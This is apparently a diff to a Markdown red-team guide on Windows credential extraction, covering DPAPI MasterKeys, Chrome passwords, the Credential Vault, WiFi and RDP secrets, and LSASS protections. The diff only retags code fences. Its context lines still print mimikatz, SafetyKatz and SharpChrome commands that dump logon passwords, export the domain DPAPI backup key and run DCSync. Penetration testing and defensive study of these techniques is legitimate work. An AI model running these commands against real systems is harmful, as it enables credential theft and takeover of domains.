@@ -4,7 +4,7 @@
 
 DPAPI (Data Protection API) encrypts secrets using a hierarchical key chain:
 
-```
+```text
 User password
     └── Derived key
             └── MasterKey (stored in %APPDATA%\Microsoft\Protect\{SID}\{GUID})
@@ -13,7 +13,7 @@ User password
 
 **MasterKey GUID locations:**
 
-```
+```text
 User MasterKeys:   C:\Users\<user>\AppData\Roaming\Microsoft\Protect\<SID>\
 System MasterKeys: C:\Windows\System32\Microsoft\Protect\S-1-5-18\User\
                    C:\Windows\System32\Microsoft\Protect\S-1-5-18\
@@ -24,7 +24,7 @@ Each domain has a domain DPAPI backup key stored in the `CN=BCKUPKEY_*` objects
 in AD. Any domain admin can extract it. With it: decrypt ALL user MasterKeys in
 the domain offline.
 
-```
+```text
 # Extract domain backup key (DA required)
 dpapi::backupkeys /export /system:DC_IP
 
@@ -42,7 +42,7 @@ Encryption.
 
 ### Pre-v128 (standard DPAPI)
 
-```
+```text
 # Location: %LOCALAPPDATA%\Google\Chrome\User Data\Default\Login Data (SQLite)
 # Blob: prefix "DPAPI" (v10) or raw DPAPI
 
@@ -57,7 +57,7 @@ dpapi::chrome /in:"Login Data" /masterkey:MASTERKEY_HEX
 
 ### App-Bound Encryption (Chrome v128+)
 
-```
+```text
 # Chrome uses a separate elevation service to protect keys
 # DPAPI blob is wrapped with app-bound key (system-level DPAPI)
 # Need SYSTEM context to decrypt the outer key
@@ -76,7 +76,7 @@ SharpChrome.exe logins /unprotect
 
 ## DPAPI: Windows Credential Vault
 
-```
+```text
 # User vault (credentials entered in Windows, mapped network drives, etc.)
 # Location: %LOCALAPPDATA%\Microsoft\Credentials\
 # or: C:\Users\<user>\AppData\Local\Microsoft\Credentials\{GUID}
@@ -100,7 +100,7 @@ dpapi::cred /in:"%localappdata%\Microsoft\Credentials" /unprotect
 
 ## DPAPI: WiFi PSK
 
-```
+```text
 # WiFi profiles stored as XML in C:\ProgramData\Microsoft\Wlansvc\Profiles\Interfaces\{IF_GUID}\
 # PSK encrypted with system DPAPI (requires SYSTEM or admin)
 
@@ -123,7 +123,7 @@ dpapi::wifi /unprotect
 
 ## DPAPI: RDP Credentials
 
-```
+```text
 # Saved RDP credentials: %LOCALAPPDATA%\Microsoft\Credentials\
 # Same vault mechanism as network credentials above
 
@@ -175,7 +175,7 @@ done
 - No cached credentials on disk
 - TGTs limited to 4 hours (no renewal)
 
-```
+```text
 # Check if target is in Protected Users
 net user TARGET /domain | findstr /i "Local Group"
 # or in Cypher:
@@ -191,7 +191,7 @@ MATCH (u:User)-[:MemberOf]->(g:Group {name:"PROTECTED USERS@CORP.LOCAL"}) RETURN
 - DPAPI keys NOT protected by Credential Guard — dpapi:: still works
 - NTLM derivation still possible via `dpapi::cred` if DPAPI blob exists
 
-```
+```text
 # Check if Credential Guard is active
 # From Windows:
 (Get-CimInstance -ClassName Win32_DeviceGuard -Namespace root\Microsoft\Windows\DeviceGuard).SecurityServicesRunning
@@ -210,7 +210,7 @@ MATCH (u:User)-[:MemberOf]->(g:Group {name:"PROTECTED USERS@CORP.LOCAL"}) RETURN
 Windows 10+ can run LSASS as Protected Process Light (PPL), blocking even admin
 access.
 
-```
+```sql
 # Check if LSASS runs as PPL
 Get-Process lsass | Select-Object -ExpandProperty ProtectionLevel
 # or check: HKLM\SYSTEM\CurrentControlSet\Control\Lsa\RunAsPPL = 1
@@ -249,7 +249,7 @@ Invoke-Mimikatz -DumpCreds
 
 ### SafetyKatz (Cobalt Strike compatible)
 
-```
+```text
 # .NET assembly, runs mimikatz in memory via PInvoke
 execute-assembly SafetyKatz.exe "sekurlsa::logonpasswords" "exit"
 execute-assembly SafetyKatz.exe "lsadump::dcsync /domain:CORP.LOCAL /all /csv" "exit"
